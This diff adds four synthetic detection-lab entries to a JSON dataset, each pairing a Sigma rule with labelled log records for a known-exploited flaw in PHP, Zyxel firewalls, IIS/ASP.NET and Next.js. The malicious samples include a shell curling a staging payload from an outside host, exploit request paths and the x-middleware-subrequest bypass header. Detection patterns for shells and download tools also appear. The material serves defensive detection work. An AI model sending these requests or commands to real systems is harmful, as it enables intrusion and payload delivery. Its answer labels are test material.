@@ -9285,6 +9285,484 @@
           "c-ip": "10.0.2.19"
         }
       ]
+    },
+    {
+      "id": "pair-php2shell",
+      "title": "KEV pair: PHP2Shell Sysmon process creation (CVE-2026-109618 / CVE-2026-109619)",
+      "description": "Synthetic Sysmon-for-Linux events from the php2shell lab. Positives: a PHP web worker spawning a shell or curl. Benign look-alike: a legitimate application shell-out (pdftotext) from the worker, which this process-creation rule flags (1 FP by design; triage the command line).",
+      "source": "07-kev-hunting/samples/pairs/php2shell-sysmon.jsonl",
+      "rule": "07-kev-hunting/detect/php2shell-sysmon-sigma.yml",
+      "totalRecords": 13,
+      "maliciousCount": 3,
+      "benignCount": 10,
+      "starterYaml": "title: PHP2Shell - PHP web worker spawned a shell or download tool (CVE-2026-109618 / CVE-2026-109619)\nid: 3f0c7a52-6b1e-4d8a-9c21-5e7b0a4d1c01\nstatus: experimental\ndescription: >\n  Sysmon-for-Linux process-creation view of the observable CISA names for\n  php2shell: \"Monitor for suspicious activity, including PHP worker processes\n  launching shells or downloading tools.\" The triggering request itself has no\n  distinctive shape (memory corruption inside PHP before application code\n  runs), so this rule keys on post-trigger behaviour. Bare CLI php (cron) is\n  not treated as a web worker. Same logic as php2shell-detect.py and Wazuh\n  rules 100100/100101. A lone hit is suspicious, not proof: known application\n  shell-outs (document conversion) are the main false-positive source.\nreferences:\n  - https://www.cisa.gov/news-events/alerts/2026/10/21/critical-vulnerabilities-php-require-immediate-patching\n  - https://github.com/cisagov/Detection_Rules/blob/develop/Sigma_Rules/2026/Web/PHP/CVE-2026-109618%20and%20CVE-2026-109619/CISA_SIGMA_261429_r2v1_CVE_2026_109618-109619_PHP2Shell_TLP_CLEAR.yaml\n  - https://github.com/php/php-src/security/advisories/GHSA-w8hw-w9fx-j79w\n  - https://www.cisa.gov/known-exploited-vulnerabilities-catalog?search_api_fulltext=CVE-2026-109618\nauthor: soc-home-lab\ndate: 2026-12-30\ntags:\n  - attack.execution\n  - attack.t1059.004\n  - cve.2026.109618\n  - cve.2026.109619\nlogsource:\n  product: linux\n  service: sysmon\n  category: process_creation\ndetection:\n  selection_worker_parent:\n    EventID: 1\n    ParentImage|contains:\n      - 'php-fpm'\n      - 'php-cgi'\n      - 'httpd'\n      - 'apache2'\n      - 'frankenphp'\n      - 'lsphp'\n  selection_shell:\n    Image|endswith:\n      - '/sh'\n      - '/bash'\n      - '/dash'\n      - '/zsh'\n  selection_download:\n    Image|endswith:\n      - '/curl'\n      - '/wget'\n  condition: selection_worker_parent and (selection_shell or selection_download)\nfalsepositives:\n  - Applications that legitimately shell out from a PHP web worker (for example PDF text extraction)\nlevel: high\n",
+      "records": [
+        {
+          "EventID": 1,
+          "Time": "2026-10-27T10:00:05Z",
+          "Computer": "web-04",
+          "User": "root",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000001}",
+          "ProcessId": 1120,
+          "Image": "/usr/sbin/php-fpm8.3",
+          "ParentImage": "/usr/sbin/php-fpm8.3",
+          "ParentProcessGuid": "{a1b2c001-0000-4000-8000-000000000000}",
+          "CommandLine": "php-fpm: pool www",
+          "_id": "php-01",
+          "_label": "benign",
+          "_reason": "normal: FPM pool spawn, cron php, admin/monitoring curl, direct worker outbound, template-cache write"
+        },
+        {
+          "EventID": 1,
+          "Time": "2026-10-27T10:05:11Z",
+          "Computer": "web-04",
+          "User": "www-data",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000002}",
+          "ProcessId": 2210,
+          "Image": "/usr/bin/php",
+          "ParentImage": "/usr/sbin/cron",
+          "ParentProcessGuid": "{a1b2c001-0000-4000-8000-000000000010}",
+          "CommandLine": "php /var/www/html/artisan schedule:run",
+          "_id": "php-02",
+          "_label": "benign",
+          "_reason": "normal: FPM pool spawn, cron php, admin/monitoring curl, direct worker outbound, template-cache write"
+        },
+        {
+          "EventID": 1,
+          "Time": "2026-10-27T10:06:40Z",
+          "Computer": "web-04",
+          "User": "root",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000003}",
+          "ProcessId": 3310,
+          "Image": "/usr/bin/curl",
+          "ParentImage": "/bin/bash",
+          "ParentProcessGuid": "{a1b2c001-0000-4000-8000-000000000011}",
+          "CommandLine": "curl -fsSL https://archive.example.com/updates.tar.gz -o /tmp/updates.tar.gz",
+          "_id": "php-03",
+          "_label": "benign",
+          "_reason": "normal: FPM pool spawn, cron php, admin/monitoring curl, direct worker outbound, template-cache write"
+        },
+        {
+          "EventID": 1,
+          "Time": "2026-10-27T10:07:22Z",
+          "Computer": "web-04",
+          "User": "www-data",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000004}",
+          "ProcessId": 4410,
+          "Image": "/usr/bin/curl",
+          "ParentImage": "/usr/bin/python3",
+          "ParentProcessGuid": "{a1b2c001-0000-4000-8000-000000000012}",
+          "CommandLine": "curl -s http://127.0.0.1/healthz",
+          "_id": "php-04",
+          "_label": "benign",
+          "_reason": "normal: FPM pool spawn, cron php, admin/monitoring curl, direct worker outbound, template-cache write"
+        },
+        {
+          "EventID": 3,
+          "Time": "2026-10-27T10:08:00Z",
+          "Computer": "web-04",
+          "User": "www-data",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000001}",
+          "ProcessId": 1120,
+          "Image": "/usr/sbin/php-fpm8.3",
+          "DestinationIp": "198.51.100.9",
+          "DestinationPort": 443,
+          "Protocol": "tcp",
+          "_id": "php-05",
+          "_label": "benign",
+          "_reason": "normal: FPM pool spawn, cron php, admin/monitoring curl, direct worker outbound, template-cache write"
+        },
+        {
+          "EventID": 11,
+          "Time": "2026-10-27T10:09:15Z",
+          "Computer": "web-04",
+          "User": "www-data",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000001}",
+          "ProcessId": 1120,
+          "Image": "/usr/sbin/php-fpm8.3",
+          "TargetFilename": "/var/www/html/storage/framework/views/9f2c41a0b7e3.php",
+          "_id": "php-06",
+          "_label": "benign",
+          "_reason": "normal: FPM pool spawn, cron php, admin/monitoring curl, direct worker outbound, template-cache write"
+        },
+        {
+          "EventID": 1,
+          "Time": "2026-10-27T10:15:33Z",
+          "Computer": "web-02",
+          "User": "www-data",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000101}",
+          "ProcessId": 5120,
+          "Image": "/bin/sh",
+          "ParentImage": "/usr/sbin/php-fpm8.3",
+          "ParentProcessGuid": "{a1b2c001-0000-4000-8000-000000000100}",
+          "CommandLine": "/bin/sh -c \"/usr/bin/pdftotext /var/www/html/uploads/doc.pdf -\"",
+          "_id": "php-07",
+          "_label": "benign",
+          "_reason": "benign look-alike: legitimate application shell-out (pdftotext) from PHP worker"
+        },
+        {
+          "EventID": 1,
+          "Time": "2026-10-27T10:22:47Z",
+          "Computer": "web-03",
+          "User": "www-data",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000201}",
+          "ProcessId": 6120,
+          "Image": "/bin/bash",
+          "ParentImage": "/usr/sbin/php-cgi",
+          "ParentProcessGuid": "{a1b2c001-0000-4000-8000-000000000200}",
+          "CommandLine": "/bin/bash",
+          "_id": "php-08",
+          "_label": "malicious",
+          "_reason": "php2shell post-trigger chain on web-03 (lab ground truth)"
+        },
+        {
+          "EventID": 1,
+          "Time": "2026-10-27T10:30:02Z",
+          "Computer": "web-01",
+          "User": "www-data",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000301}",
+          "ProcessId": 7120,
+          "Image": "/bin/sh",
+          "ParentImage": "/usr/sbin/php-fpm8.3",
+          "ParentProcessGuid": "{a1b2c001-0000-4000-8000-000000000300}",
+          "CommandLine": "/bin/sh -c \"curl -s http://203.0.113.50/stage -o /tmp/.cache/stage\"",
+          "_id": "php-09",
+          "_label": "malicious",
+          "_reason": "php2shell post-trigger chain on web-01 (lab ground truth)"
+        },
+        {
+          "EventID": 1,
+          "Time": "2026-10-27T10:30:03Z",
+          "Computer": "web-01",
+          "User": "www-data",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000302}",
+          "ProcessId": 7121,
+          "Image": "/usr/bin/curl",
+          "ParentImage": "/bin/sh",
+          "ParentProcessGuid": "{a1b2c001-0000-4000-8000-000000000301}",
+          "CommandLine": "curl -s http://203.0.113.50/stage -o /tmp/.cache/stage",
+          "_id": "php-10",
+          "_label": "benign",
+          "_reason": "attack-host follow-on: curl spawned by the shell (parent is not the PHP worker); chained case is caught by correlation in php2shell-detect.py",
+          "_context": true
+        },
+        {
+          "EventID": 3,
+          "Time": "2026-10-27T10:30:04Z",
+          "Computer": "web-01",
+          "User": "www-data",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000302}",
+          "ProcessId": 7121,
+          "Image": "/usr/bin/curl",
+          "DestinationIp": "203.0.113.50",
+          "DestinationPort": 80,
+          "Protocol": "tcp",
+          "_id": "php-11",
+          "_label": "benign",
+          "_reason": "attack-host follow-on event (network/file); scored as context, not a process-creation target \u2014 php2shell post-trigger chain on web-01 (lab ground truth)",
+          "_context": true
+        },
+        {
+          "EventID": 11,
+          "Time": "2026-10-27T10:30:31Z",
+          "Computer": "web-01",
+          "User": "www-data",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000300}",
+          "ProcessId": 7110,
+          "Image": "/usr/sbin/php-fpm8.3",
+          "TargetFilename": "/var/www/html/wp-content/uploads/cache.php",
+          "_id": "php-12",
+          "_label": "benign",
+          "_reason": "attack-host follow-on event (network/file); scored as context, not a process-creation target \u2014 php2shell post-trigger chain on web-01 (lab ground truth)",
+          "_context": true
+        },
+        {
+          "EventID": 1,
+          "Time": "2026-10-27T10:35:48Z",
+          "Computer": "web-05",
+          "User": "www-data",
+          "ProcessGuid": "{a1b2c001-0000-4000-8000-000000000401}",
+          "ProcessId": 8120,
+          "Image": "/usr/bin/curl",
+          "ParentImage": "/usr/sbin/php-fpm8.3",
+          "ParentProcessGuid": "{a1b2c001-0000-4000-8000-000000000400}",
+          "CommandLine": "curl -s http://198.51.100.44/update -o /tmp/update",
+          "_id": "php-13",
+          "_label": "malicious",
+          "_reason": "php2shell post-trigger chain on web-05 (lab ground truth)"
+        }
+      ]
+    },
+    {
+      "id": "pair-zyxel-2022-0342",
+      "title": "KEV pair: Zyxel CGI authentication bypass (CVE-2022-0342)",
+      "description": "Synthetic Zyxel web logs. Positives: POST /cgi-bin/zysh-cgi (CISA Sigma 261471 request branch). Benign look-alikes: GET of the same CGI, login POST, config export POST.",
+      "source": "07-kev-hunting/samples/pairs/cve-2022-0342-zyxel.jsonl",
+      "rule": "07-kev-hunting/detect/cve-2022-0342-zyxel-sigma.yml",
+      "totalRecords": 8,
+      "maliciousCount": 3,
+      "benignCount": 5,
+      "starterYaml": "title: Zyxel firewall CGI authentication bypass - POST to /cgi-bin/zysh-cgi (CVE-2022-0342)\nid: 3f0c7a52-6b1e-4d8a-9c21-5e7b0a4d1c02\nstatus: experimental\ndescription: >\n  Web-log rule for CVE-2022-0342. Follows the request branch of CISA's public\n  Sigma rule 261471.r1.v1: HTTP POST requests to \"/cgi-bin/zysh-cgi\" on\n  affected Zyxel firewall web interfaces. CISA rates the false-positive rate\n  low-moderate. A hit is a lead to triage against admin logons and config\n  changes, not proof of compromise. The config-export branch of the CISA rule\n  (/cgi-bin/export-cgi?category=config&arg0=startup-config.conf) is kept as a\n  separate lead and is not scored as malicious here.\nreferences:\n  - https://github.com/cisagov/Detection_Rules/blob/develop/BOD-26-04/2022/CVE-2022-0342/CISA_SIGMA_261471_r1v1_CVE-2022-0342_Zylex_Improper_Authentication_TLP_CLEAR.yaml\n  - https://hnsecurity.it/it/blog/zyxel-authentication-bypass-patch-analysis-cve-2022-0342/\n  - https://www.zyxel.com/support/Zyxel-security-advisory-for-authentication-bypass-vulnerability-of-firewalls.shtml\n  - https://www.cisa.gov/known-exploited-vulnerabilities-catalog?search_api_fulltext=CVE-2022-0342\nauthor: soc-home-lab\ndate: 2026-12-30\ntags:\n  - attack.initial_access\n  - attack.t1190\n  - cve.2022.0342\nlogsource:\n  category: webserver\ndetection:\n  selection_post:\n    cs-method: POST\n  selection_cgi:\n    cs-uri-stem|contains: '/cgi-bin/zysh-cgi'\n  condition: selection_post and selection_cgi\nfalsepositives:\n  - Administrative automation that posts to zysh-cgi through an authenticated session\nlevel: high\n",
+      "records": [
+        {
+          "_label": "malicious",
+          "_reason": "POST /cgi-bin/zysh-cgi (CISA Sigma 261471 request branch)",
+          "cs-method": "POST",
+          "cs-uri-stem": "/cgi-bin/zysh-cgi",
+          "cs-uri-query": "",
+          "sc-status": 200,
+          "c-ip": "203.0.113.80",
+          "_id": "cve-2022-0342-zyxel-01"
+        },
+        {
+          "_label": "malicious",
+          "_reason": "POST /cgi-bin/zysh-cgi with query",
+          "cs-method": "POST",
+          "cs-uri-stem": "/cgi-bin/zysh-cgi",
+          "cs-uri-query": "c=1",
+          "sc-status": 200,
+          "c-ip": "203.0.113.81",
+          "_id": "cve-2022-0342-zyxel-02"
+        },
+        {
+          "_label": "malicious",
+          "_reason": "POST /cgi-bin/zysh-cgi answered 302",
+          "cs-method": "POST",
+          "cs-uri-stem": "/cgi-bin/zysh-cgi",
+          "cs-uri-query": "",
+          "sc-status": 302,
+          "c-ip": "198.51.100.80",
+          "_id": "cve-2022-0342-zyxel-03"
+        },
+        {
+          "_label": "benign",
+          "_reason": "benign look-alike: GET of the login page referencing zysh-cgi path",
+          "cs-method": "GET",
+          "cs-uri-stem": "/cgi-bin/zysh-cgi",
+          "cs-uri-query": "",
+          "sc-status": 200,
+          "c-ip": "192.0.2.10",
+          "_id": "cve-2022-0342-zyxel-04"
+        },
+        {
+          "_label": "benign",
+          "_reason": "benign look-alike: POST to login CGI",
+          "cs-method": "POST",
+          "cs-uri-stem": "/cgi-bin/login.cgi",
+          "cs-uri-query": "",
+          "sc-status": 200,
+          "c-ip": "192.0.2.11",
+          "_id": "cve-2022-0342-zyxel-05"
+        },
+        {
+          "_label": "benign",
+          "_reason": "normal admin GUI page",
+          "cs-method": "GET",
+          "cs-uri-stem": "/",
+          "cs-uri-query": "",
+          "sc-status": 200,
+          "c-ip": "192.0.2.12",
+          "_id": "cve-2022-0342-zyxel-06"
+        },
+        {
+          "_label": "benign",
+          "_reason": "benign look-alike: POST to export-cgi config backup (separate CISA lead, not scored malicious)",
+          "cs-method": "POST",
+          "cs-uri-stem": "/cgi-bin/export-cgi",
+          "cs-uri-query": "category=config&arg0=startup-config.conf",
+          "sc-status": 200,
+          "c-ip": "192.0.2.13",
+          "_id": "cve-2022-0342-zyxel-07"
+        },
+        {
+          "_label": "benign",
+          "_reason": "normal static asset",
+          "cs-method": "GET",
+          "cs-uri-stem": "/ext-js/app.js",
+          "cs-uri-query": "",
+          "sc-status": 200,
+          "c-ip": "192.0.2.14",
+          "_id": "cve-2022-0342-zyxel-08"
+        }
+      ]
+    },
+    {
+      "id": "pair-nemesiis-2026-142748",
+      "title": "KEV pair: NemesIIS ASP.NET path (CVE-2026-142748)",
+      "description": "Synthetic IIS logs. Positives: dot-directory segment with three or more dots plus a Unicode double quote (Corelight Suspicious_Path). Benign look-alikes: three-dot folder without quote, quote without dots, cookieless session URL, plain ../ probe.",
+      "source": "07-kev-hunting/samples/pairs/cve-2026-142748-nemesiis.jsonl",
+      "rule": "07-kev-hunting/detect/cve-2026-142748-nemesiis-sigma.yml",
+      "totalRecords": 8,
+      "maliciousCount": 3,
+      "benignCount": 5,
+      "starterYaml": "title: NemesIIS - dot-directory traversal plus Unicode quote in ASP.NET request path (CVE-2026-142748)\nid: 3f0c7a52-6b1e-4d8a-9c21-5e7b0a4d1c03\nstatus: experimental\ndescription: >\n  Web-log rule for CVE-2026-142748 (NemesIIS). Mirrors the Corelight Labs\n  Zeek notice Suspicious_Path: the decoded path contains both an unusual\n  dot-directory segment (three or more dots, e.g. \".../\") and a Unicode\n  double quote (U+201C / U+201D, or their %E2%80%9C / %E2%80%9D encodings as\n  they appear in IIS logs). Corelight notes injected code can run before a\n  later ASP.NET exception, so error responses are not excluded. Requests\n  that only carry one of the two features are not matched.\nreferences:\n  - https://corelight.com/blog/nemesiis-cve-2026-142748-iis-aspnet-detections\n  - https://github.com/cisagov/Detection_Rules/blob/develop/BOD-26-04/2026/CVE-2026-142748/CISA_SIGMA_261475_r1v1_CVE-2026-142748__NemesIIS_Cmprehensive_TLP_CLEAR.yaml\n  - https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748\n  - https://www.cisa.gov/known-exploited-vulnerabilities-catalog?search_api_fulltext=CVE-2026-142748\nauthor: soc-home-lab\ndate: 2026-12-30\ntags:\n  - attack.initial_access\n  - attack.t1190\n  - cve.2026.142748\nlogsource:\n  product: windows\n  service: iis\ndetection:\n  selection_dots:\n    cs-uri-stem|contains:\n      - '.../'\n      - '...%2f'\n      - '...\\'\n      - '...%5c'\n  selection_quote:\n    cs-uri-stem|contains:\n      - '%E2%80%9C'\n      - '%E2%80%9D'\n      - \"\u201c\"\n      - \"\u201d\"\n  condition: selection_dots and selection_quote\nfalsepositives:\n  - Unusual but legitimate URLs that combine a three-dot segment with a curly quote (rare)\nlevel: high\n",
+      "records": [
+        {
+          "_label": "malicious",
+          "_reason": "dot-directory '.../' plus encoded Unicode left double quote %E2%80%9C (Corelight Suspicious_Path)",
+          "cs-method": "GET",
+          "cs-uri-stem": "/(S(X))/.../.../.../default.aspx/%E2%80%9C",
+          "sc-status": 500,
+          "c-ip": "203.0.113.90",
+          "_id": "cve-2026-142748-nemesiis-01"
+        },
+        {
+          "_label": "malicious",
+          "_reason": "dot-directory plus encoded Unicode right double quote %E2%80%9D, 200 response",
+          "cs-method": "GET",
+          "cs-uri-stem": "/.../.../app.aspx/%E2%80%9D",
+          "sc-status": 200,
+          "c-ip": "203.0.113.91",
+          "_id": "cve-2026-142748-nemesiis-02"
+        },
+        {
+          "_label": "malicious",
+          "_reason": "encoded slash %2f after three dots plus Unicode quote",
+          "cs-method": "GET",
+          "cs-uri-stem": "/...%2f...%2fpage.aspx/%E2%80%9C",
+          "sc-status": 404,
+          "c-ip": "198.51.100.90",
+          "_id": "cve-2026-142748-nemesiis-03"
+        },
+        {
+          "_label": "benign",
+          "_reason": "benign look-alike: literal three-dot folder name without quote",
+          "cs-method": "GET",
+          "cs-uri-stem": "/docs/.../index.html",
+          "sc-status": 200,
+          "c-ip": "192.0.2.20",
+          "_id": "cve-2026-142748-nemesiis-04"
+        },
+        {
+          "_label": "benign",
+          "_reason": "benign look-alike: curly quote in a search path without dot-directory",
+          "cs-method": "GET",
+          "cs-uri-stem": "/search/%E2%80%9Cquote%E2%80%9D",
+          "sc-status": 200,
+          "c-ip": "192.0.2.21",
+          "_id": "cve-2026-142748-nemesiis-05"
+        },
+        {
+          "_label": "benign",
+          "_reason": "benign look-alike: normal cookieless session URL",
+          "cs-method": "GET",
+          "cs-uri-stem": "/(S(abc123))/default.aspx",
+          "sc-status": 200,
+          "c-ip": "192.0.2.22",
+          "_id": "cve-2026-142748-nemesiis-06"
+        },
+        {
+          "_label": "benign",
+          "_reason": "benign look-alike: ordinary ../ traversal probe returning 404",
+          "cs-method": "GET",
+          "cs-uri-stem": "/../../windows/win.ini",
+          "sc-status": 404,
+          "c-ip": "192.0.2.23",
+          "_id": "cve-2026-142748-nemesiis-07"
+        },
+        {
+          "_label": "benign",
+          "_reason": "normal default page",
+          "cs-method": "GET",
+          "cs-uri-stem": "/default.aspx",
+          "sc-status": 200,
+          "c-ip": "192.0.2.24",
+          "_id": "cve-2026-142748-nemesiis-08"
+        }
+      ]
+    },
+    {
+      "id": "pair-nextjs-2025-29927",
+      "title": "KEV pair: Next.js middleware bypass (CVE-2025-29927)",
+      "description": "Synthetic proxy logs that record request headers. Positives: external requests carrying x-middleware-subrequest (Vercel advisory workaround). Benign look-alikes: /admin without the header, 'middleware' in the URL path, another x-middleware-* header.",
+      "source": "07-kev-hunting/samples/pairs/cve-2025-29927-nextjs.jsonl",
+      "rule": "07-kev-hunting/detect/cve-2025-29927-nextjs-sigma.yml",
+      "totalRecords": 8,
+      "maliciousCount": 4,
+      "benignCount": 4,
+      "starterYaml": "title: Next.js middleware authorization bypass - external x-middleware-subrequest header (CVE-2025-29927)\nid: 3f0c7a52-6b1e-4d8a-9c21-5e7b0a4d1c04\nstatus: experimental\ndescription: >\n  Rule for CVE-2025-29927. The Vercel advisory workaround is to \"prevent\n  external user requests which contain the x-middleware-subrequest header\n  from reaching your Next.js application\". This rule matches requests that\n  carry that header (values published by the discoverers and listed in CISA\n  Sigma rule 261477.r1.v1, e.g. middleware, src/middleware, pages/_middleware,\n  or the five-fold repeated form). Requires a proxy/WAF log that records\n  request headers; default combined access logs do not. Internal Next.js\n  subrequests can legitimately carry the header, so hits need source triage.\nreferences:\n  - https://github.com/vercel/next.js/security/advisories/GHSA-f82v-jwr5-mffw\n  - https://zhero-web-sec.github.io/research-and-things/nextjs-and-the-corrupt-middleware\n  - https://github.com/cisagov/Detection_Rules/blob/develop/BOD-26-04/2025/CVE-2025-29927/CISA_SIGMA_261477_r1v1_CVE-2025-29927_NextJS_Middleware_Bypass_TLP_CLEAR.yaml\n  - https://www.cisa.gov/known-exploited-vulnerabilities-catalog?search_api_fulltext=CVE-2025-29927\nauthor: soc-home-lab\ndate: 2026-12-30\ntags:\n  - attack.initial_access\n  - attack.t1190\n  - cve.2025.29927\nlogsource:\n  category: webserver\ndetection:\n  selection_header:\n    request_headers|contains: 'x-middleware-subrequest'\n  selection_value:\n    request_headers|contains:\n      - 'middleware'\n      - 'src/middleware'\n      - 'pages/_middleware'\n  condition: selection_header and selection_value\nfalsepositives:\n  - Legitimate internal Next.js middleware subrequests if internal traffic reaches the same log\nlevel: high\n",
+      "records": [
+        {
+          "_label": "malicious",
+          "_reason": "external request carrying x-middleware-subrequest: middleware",
+          "cs-method": "GET",
+          "cs-uri-stem": "/admin",
+          "request_headers": "x-middleware-subrequest: middleware",
+          "sc-status": 200,
+          "c-ip": "203.0.113.95",
+          "_id": "cve-2025-29927-nextjs-01"
+        },
+        {
+          "_label": "malicious",
+          "_reason": "x-middleware-subrequest: src/middleware",
+          "cs-method": "GET",
+          "cs-uri-stem": "/dashboard",
+          "request_headers": "user-agent: Mozilla/5.0 | x-middleware-subrequest: src/middleware",
+          "sc-status": 200,
+          "c-ip": "203.0.113.96",
+          "_id": "cve-2025-29927-nextjs-02"
+        },
+        {
+          "_label": "malicious",
+          "_reason": "x-middleware-subrequest repeated five times (recursion limit bypass form)",
+          "cs-method": "GET",
+          "cs-uri-stem": "/admin/users",
+          "request_headers": "X-Middleware-Subrequest: middleware:middleware:middleware:middleware:middleware",
+          "sc-status": 200,
+          "c-ip": "198.51.100.95",
+          "_id": "cve-2025-29927-nextjs-03"
+        },
+        {
+          "_label": "malicious",
+          "_reason": "x-middleware-subrequest: pages/_middleware (legacy pages router)",
+          "cs-method": "GET",
+          "cs-uri-stem": "/dashboard/team/admin",
+          "request_headers": "x-middleware-subrequest: pages/_middleware",
+          "sc-status": 200,
+          "c-ip": "198.51.100.96",
+          "_id": "cve-2025-29927-nextjs-04"
+        },
+        {
+          "_label": "benign",
+          "_reason": "normal request to /admin without the header (redirected to login)",
+          "cs-method": "GET",
+          "cs-uri-stem": "/admin",
+          "request_headers": "user-agent: Mozilla/5.0",
+          "sc-status": 307,
+          "c-ip": "192.0.2.30",
+          "_id": "cve-2025-29927-nextjs-05"
+        },
+        {
+          "_label": "benign",
+          "_reason": "benign look-alike: URL path contains the word middleware",
+          "cs-method": "GET",
+          "cs-uri-stem": "/docs/middleware",
+          "request_headers": "user-agent: Mozilla/5.0",
+          "sc-status": 200,
+          "c-ip": "192.0.2.31",
+          "_id": "cve-2025-29927-nextjs-06"
+        },
+        {
+          "_label": "benign",
+          "_reason": "benign look-alike: other x-middleware-* header",
+          "cs-method": "GET",
+          "cs-uri-stem": "/",
+          "request_headers": "x-middleware-prefetch: 1",
+          "sc-status": 200,
+          "c-ip": "192.0.2.32",
+          "_id": "cve-2025-29927-nextjs-07"
+        },
+        {
+          "_label": "benign",
+          "_reason": "normal static chunk",
+          "cs-method": "GET",
+          "cs-uri-stem": "/_next/static/chunk.js",
+          "request_headers": "",
+          "sc-status": 200,
+          "c-ip": "192.0.2.33",
+          "_id": "cve-2025-29927-nextjs-08"
+        }
+      ]
     }
   ]
 }
